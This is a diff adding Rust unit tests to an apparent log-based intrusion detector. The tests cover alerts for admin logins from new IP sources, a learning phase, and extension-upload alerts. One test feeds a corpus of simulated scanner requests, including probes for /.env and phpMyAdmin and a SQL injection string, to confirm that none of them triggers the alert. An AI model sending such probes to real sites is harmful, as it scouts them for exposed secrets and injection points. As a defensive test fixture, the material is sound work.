+    const UA_WIN: &str = "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:133.0) Gecko/20100101 Firefox/133.0";
+    const UA_MAC: &str = "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0 Safari/537.36";
+
+    fn l(ip: &str, method: &str, target: &str, status: u16, ua: &str) -> Req {
+        parse_line(&format!(r#"{ip} - - [20/Dec/2026:10:00:00 +0100] "{method} {target} HTTP/1.1" {status} 1800 "https://shop.example/admin" "{ua}""#)).unwrap()
+    }
+
+    const DAY: i64 = 86_400;
+
+    fn analyzer_after_learning() -> Analyzer {
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        let now = now_s();
+        let mut s = admin_sources::AdminSources::new(now - 8 * DAY);
+        // the regular admin was seen during the learning phase (nothing is reported then)
+        assert!(s.observe("access.log", "198.51.100.10", now - 8 * DAY + 3600).is_none());
+        a.set_admin_sources(s);
+        a
+    }
+
+    fn new_source_hits(outs: &[Out]) -> Vec<&Detection> {
+        outs.iter().filter_map(|o| if let Out::Detect(d) = o { (d.rule == "admin_login_new_source").then_some(d) } else { None }).collect()
+    }
+
+    /// the two logins of 21.12.2026: Shopware admin token from two VPN exit nodes (Mac Chrome) after the regular admin (Windows Firefox)
+    #[test]
+    fn shopware_logins_from_two_new_sources() {
+        let mut a = analyzer_after_learning();
+        let o = a.feed(&l("198.51.100.10", "POST", "/api/oauth/token", 200, UA_WIN), "access.log");
+        assert!(new_source_hits(&o).is_empty(), "known admin source");
+        let o = a.feed(&l("203.0.113.50", "POST", "/api/oauth/token", 200, UA_MAC), "access.log");
+        let h = new_source_hits(&o);
+        assert_eq!(h.len(), 1);
+        assert_eq!(h[0].severity, "info");
+        assert!(h[0].detail.contains("Application: Shopware") && h[0].detail.contains("From: 203.0.113.50") && h[0].detail.contains("Endpoint class: api_oauth_token"), "{}", h[0].detail);
+        // privacy: neither user agent nor URL nor query in the report
+        assert!(!h[0].detail.contains("Mozilla") && !h[0].detail.contains("/api/oauth") && !h[0].title.contains("Mozilla"));
+        let o = a.feed(&l("203.0.113.51", "POST", "/api/oauth/token", 200, UA_MAC), "access.log");
+        assert_eq!(new_source_hits(&o).len(), 1);
+        // the same source again: learned, silent
+        let o = a.feed(&l("203.0.113.50", "POST", "/api/oauth/token", 200, UA_MAC), "access.log");
+        assert!(new_source_hits(&o).is_empty());
+    }
+
+    #[test]
+    fn learning_phase_never_reports() {
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        a.set_admin_sources(admin_sources::AdminSources::new(now_s() - 2 * DAY));
+        let o = a.feed(&l("203.0.113.50", "POST", "/api/oauth/token", 200, UA_MAC), "access.log");
+        assert!(new_source_hits(&o).is_empty());
+    }
+
+    #[test]
+    fn wordpress_admin_page_from_new_source() {
+        let mut a = analyzer_after_learning();
+        let o = a.feed(&l("192.0.2.9", "GET", "/wp-admin/plugins.php", 200, UA_MAC), "access.log");
+        let h = new_source_hits(&o);
+        assert_eq!(h.len(), 1);
+        assert!(h[0].detail.contains("Application: WordPress"));
+        // redirect to the login (no session) is no admin request
+        let o = a.feed(&l("192.0.2.10", "GET", "/wp-admin/", 302, UA_MAC), "access.log");
+        assert!(new_source_hits(&o).is_empty());
+    }
+
+    /// attacker/scanner traffic (probing, failed logins, public handlers, login forms) never produces the report
+    #[test]
+    fn scanner_corpus_is_silent() {
+        let mut a = analyzer_after_learning();
+        let ip = "198.51.100.77";
+        let lines: Vec<Req> = vec![
+            l(ip, "POST", "/api/oauth/token", 400, UA_MAC),
+            l(ip, "POST", "/api/oauth/token", 401, UA_MAC),
+            l(ip, "GET", "/api/oauth/token", 404, UA_MAC),
+            l(ip, "POST", "/wp-login.php", 200, UA_MAC),
+            l(ip, "POST", "/wp-login.php", 302, UA_MAC),
+            l(ip, "GET", "/wp-admin/", 302, UA_MAC),
+            l(ip, "POST", "/wp-admin/admin-ajax.php", 200, UA_MAC),
+            l(ip, "GET", "/wp-admin/load-scripts.php?c=1&load%5B%5D=jquery", 200, UA_MAC),
+            l(ip, "GET", "/wp-admin/install.php", 200, UA_MAC),
+            l(ip, "GET", "/administrator/index.php", 200, UA_MAC),
+            l(ip, "POST", "/administrator/index.php", 303, UA_MAC),
+            l(ip, "GET", "/phpmyadmin/", 200, UA_MAC),
+            l(ip, "GET", "/phpmyadmin/index.php", 200, UA_MAC),
+            l(ip, "GET", "/typo3/", 200, UA_MAC),
+            l(ip, "GET", "/login", 200, UA_MAC),
+            l(ip, "GET", "/.env", 404, UA_MAC),
+            l(ip, "GET", "/xmlrpc.php", 405, UA_MAC),
+            l(ip, "GET", "/index.php?id=1%20UNION%20SELECT%201", 200, UA_MAC),
+            l(ip, "GET", "/admin", 404, UA_MAC),
+            l(ip, "GET", "/shop/product-1", 200, UA_MAC),
+        ];
+        for r in &lines {
+            let o = a.feed(r, "access.log");
+            assert!(new_source_hits(&o).is_empty(), "{} {}", r.method, r.path);
+        }
+    }
+
+    fn upload_detail(outs: &[Out]) -> Option<String> {
+        outs.iter().find_map(|o| if let Out::Detect(d) = o { (d.rule == "web_code_uploaded").then(|| d.detail.clone()) } else { None })
+    }
+
+    /// 0.9.21 review H3: the upload alert carries the line "Source known" ONLY for a source with a history of strong admin requests
+    #[test]
+    fn upload_alert_carries_positive_evidence_only_for_known_admins() {
+        let now = now_s();
+        let mut a = Analyzer::new(Arc::new(RecentPhp::default()));
+        let mut s = admin_sources::AdminSources::new(now - 30 * DAY);
+        for d in [20, 14, 9] {
+            s.observe_req("access.log", "198.51.100.10", now - d * DAY, ("Shopware", "api_oauth_token"), 1600);
+        }
+        s.observe_req("access.log", "198.51.100.20", now - 3 * DAY, ("Shopware", "api_oauth_token"), 1600);
+        a.set_admin_sources(s);
+        let d = upload_detail(&a.feed(&l("198.51.100.10", "POST", "/api/_action/extension/upload", 204, UA_WIN), "access.log")).expect("upload alert");
+        assert!(d.contains("
+Source known: first seen 20 days ago, 3 admin requests"), "{d}");
+        // new source, source seen only 3 days ago, never seen: no line
+        for ip in ["198.51.100.20", "203.0.113.50"] {
+            let d = upload_detail(&a.feed(&l(ip, "POST", "/api/_action/extension/upload", 204, UA_MAC), "access.log")).expect("upload alert");
+            assert!(d.contains("Source known: first seen 3 days ago") == (ip == "198.51.100.20"), "{ip}: {d}");
+        }
+        // module without state (off, lost, learning): no line
+        let mut b = Analyzer::new(Arc::new(RecentPhp::default()));
+        b.set_admin_sources(admin_sources::AdminSources::new(now - 2 * DAY));
+        let d = upload_detail(&b.feed(&l("198.51.100.10", "POST", "/api/_action/extension/upload", 204, UA_WIN), "access.log")).expect("upload alert");
+        assert!(!d.contains("Source known"), "{d}");
     }
 }
